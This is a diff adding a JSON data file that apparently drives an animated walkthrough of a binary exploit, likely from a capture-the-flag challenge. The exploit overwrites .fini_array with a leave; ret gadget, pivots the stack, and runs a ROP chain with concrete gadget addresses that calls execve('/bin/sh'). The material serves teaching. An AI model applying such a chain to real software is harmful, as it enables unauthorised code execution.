@@ -1,0 +1,251 @@
+{
+  "legend": [
+    ["write", "just written"],
+    ["read", "read or called"]
+  ],
+  "tagTones": {
+    "rsp": "warning"
+  },
+  "sections": [
+    {
+      "title": ".fini_array",
+      "rows": [
+        {
+          "key": "s0",
+          "label": "0x4b40f0",
+          "value": "0x402960",
+          "note": "<b>slot 0</b> = __libc_csu_fini"
+        },
+        {
+          "key": "s1",
+          "label": "0x4b40f8",
+          "value": "0x401b6d",
+          "note": "<b>slot 1</b> = main"
+        }
+      ]
+    },
+    {
+      "title": "The ROP chain",
+      "rows": [
+        {
+          "key": "s2",
+          "label": "0x4b4100",
+          "value": "0x41e4af",
+          "note": "<b>pop rax; ret</b>"
+        },
+        {
+          "key": "s3",
+          "label": "0x4b4108",
+          "value": "0x3b",
+          "note": "execve"
+        },
+        {
+          "key": "s4",
+          "label": "0x4b4110",
+          "value": "0x401696",
+          "note": "<b>pop rdi; ret</b>"
+        },
+        {
+          "key": "s5",
+          "label": "0x4b4118",
+          "value": "0x4b4148",
+          "note": "→ \"/bin/sh\""
+        },
+        {
+          "key": "s6",
+          "label": "0x4b4120",
+          "value": "0x406c30",
+          "note": "<b>pop rsi; ret</b>"
+        },
+        {
+          "key": "s7",
+          "label": "0x4b4128",
+          "value": "0x0",
+          "note": "argv = NULL"
+        },
+        {
+          "key": "s8",
+          "label": "0x4b4130",
+          "value": "0x446e35",
+          "note": "<b>pop rdx; ret</b>"
+        },
+        {
+          "key": "s9",
+          "label": "0x4b4138",
+          "value": "0x0",
+          "note": "envp = NULL"
+        },
+        {
+          "key": "s10",
+          "label": "0x4b4140",
+          "value": "0x4022b4",
+          "note": "<b>syscall</b>"
+        },
+        {
+          "key": "s11",
+          "label": "0x4b4148",
+          "value": "\"/bin/sh\"",
+          "note": "the string"
+        }
+      ]
+    },
+    {
+      "title": "The counter, one byte",
+      "rows": [
+        {
+          "key": "cnt",
+          "label": "0x4b9330",
+          "value": "0",
+          "note": "main call 1,536"
+        }
+      ]
+    }
+  ],
+  "phases": [
+    {
+      "label": "Write 7",
+      "tone": "warning",
+      "steps": [
+        {
+          "label": "write 7",
+          "title": "Write 7: only slot 0",
+          "code": "addr: 4931824           <b>; 0x4b40f0</b>\ndata: p64(0x401c4b)",
+          "values": [
+            ["main call", "1,537", true],
+            ["counter", "1", true]
+          ],
+          "body": "We send only 8 bytes, so slot 1 is still <code>main</code>.",
+          "set": {
+            "s0": ["0x401c4b", "<b>slot 0</b> = leave; ret"],
+            "cnt": ["1", "main call 1,537"]
+          }
+        }
+      ]
+    },
+    {
+      "label": "Through main",
+      "tone": "info",
+      "steps": [
+        {
+          "label": "slot 0",
+          "title": "__libc_csu_fini calls slot 0",
+          "code": "call [rbp+rbx*8]    <b>; rbx = 0</b>",
+          "values": [
+            ["rbp", "0x4b40f0"],
+            ["rbx", "0", true],
+            ["rip", "0x401c4b", true]
+          ],
+          "body": "<code>main</code> returns, and the loop goes on to slot 0. <code>rbp</code> is the address of <code>.fini_array</code>, because <code>__libc_csu_fini</code> uses it as the base of the array.",
+          "note": "This step is the same as in variant 1.",
+          "read": ["s0"],
+          "tags": {
+            "s0": "rbp"
+          }
+        },
+        {
+          "label": "leave; ret",
+          "title": "leave; ret moves the stack",
+          "code": "leave    <b>; rsp = 0x4b40f0, then pop rbp</b>\nret      <b>; pop rip: slot 1</b>",
+          "values": [
+            ["rsp", "0x4b4100", true],
+            ["rbp", "0x401c4b", true],
+            ["rip", "0x401b6d", true]
+          ],
+          "read": ["s0", "s1"],
+          "tags": {
+            "s2": "rsp"
+          },
+          "body": "The stack is now in our data, and the program is at the beginning of <code>main</code>.",
+          "note": "From now on, main uses .fini_array as its stack."
+        },
+        {
+          "label": "frame",
+          "title": "main creates its stack frame",
+          "code": "push rbp             <b>; to 0x4b40f8</b>\nmov  rbp, rsp\nsub  rsp, 0x30\nmov  rax, fs:[0x28]\nmov  [rbp-0x8], rax  <b>; to 0x4b40f0</b>",
+          "values": [
+            ["rbp", "0x4b40f8", true],
+            ["rsp", "0x4b40c8", true]
+          ],
+          "body": "The saved <code>rbp</code> overwrites slot 1, and the canary overwrites slot 0. The frame is below the chain, so the chain does not change.",
+          "tags": {
+            "s1": "rbp"
+          },
+          "set": {
+            "s0": ["0x5baa…e100", "the canary"],
+            "s1": ["0x401c4b", "the saved rbp"]
+          }
+        },
+        {
+          "label": "skip",
+          "title": "The counter is 2, so main does nothing",
+          "code": "counter++;\nif (counter == 1) {  <b>// false</b>\n  ...\n}",
+          "values": [
+            ["main call", "1,538", true],
+            ["counter", "2", true]
+          ],
+          "body": "<code>main</code> jumps to its end, and there is no 8th <code>addr:</code>. Then, it checks the canary, which is the value that it just wrote.",
+          "read": ["s0"],
+          "tags": {
+            "s1": "rbp"
+          },
+          "set": {
+            "cnt": ["2", "main call 1,538"]
+          }
+        }
+      ]
+    },
+    {
+      "label": "Shell",
+      "tone": "success",
+      "steps": [
+        {
+          "label": "return",
+          "title": "main returns into the chain",
+          "code": "leave    <b>; rsp = 0x4b40f8, then pop rbp</b>\nret      <b>; pop rip: pop rax; ret</b>",
+          "values": [
+            ["rsp", "0x4b4108", true],
+            ["rip", "0x41e4af", true]
+          ],
+          "body": "<code>leave</code> removes the frame, so <code>rsp</code> is <code>0x4b4100</code> again. <code>ret</code> takes the first gadget from there.",
+          "read": ["s1", "s2"],
+          "tags": {
+            "s3": "rsp"
+          }
+        },
+        {
+          "label": "registers",
+          "title": "The chain sets four registers",
+          "code": "pop rax; ret    <b>; rax = 0x3b</b>\npop rdi; ret    <b>; rdi = 0x4b4148</b>\npop rsi; ret    <b>; rsi = 0</b>\npop rdx; ret    <b>; rdx = 0</b>",
+          "values": [
+            ["rax", "0x3b", true],
+            ["rdi", "0x4b4148", true],
+            ["rsi", "0", true],
+            ["rdx", "0", true],
+            ["rsp", "0x4b4140", true]
+          ],
+          "body": "Each <code>pop</code> takes its value from the chain, and each <code>ret</code> goes to the next gadget.",
+          "read": ["s2", "s3", "s4", "s5", "s6", "s7", "s8", "s9"],
+          "tags": {
+            "s10": "rsp"
+          }
+        },
+        {
+          "label": "shell",
+          "title": "execve(\"/bin/sh\", NULL, NULL)",
+          "code": "syscall",
+          "values": [
+            ["rip", "0x4022b4", true],
+            ["rsp", "0x4b4148", true],
+            ["rax", "0x3b"],
+            ["rdi", "0x4b4148"]
+          ],
+          "body": "The last <code>ret</code> jumps to <code>syscall</code>, and we get a shell.",
+          "read": ["s10", "s11"],
+          "tags": {
+            "s11": "rsp"
+          }
+        }
+      ]
+    }
+  ]
+}
